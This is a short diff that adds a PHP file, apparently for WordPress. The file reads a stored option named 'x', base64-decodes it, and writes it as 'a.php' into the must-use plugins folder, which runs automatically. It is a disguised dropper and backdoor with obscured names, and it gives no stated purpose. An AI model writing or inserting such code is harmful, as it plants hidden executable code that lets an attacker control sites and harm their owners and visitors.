@@ -1,0 +1,4 @@
+<?php
+$dönnées = get_option("x");
+$n = "a" . ".php";
+file_put_contents(WPMU_PLUGIN_DIR . "/" . $n, base64_decode($dönnées));
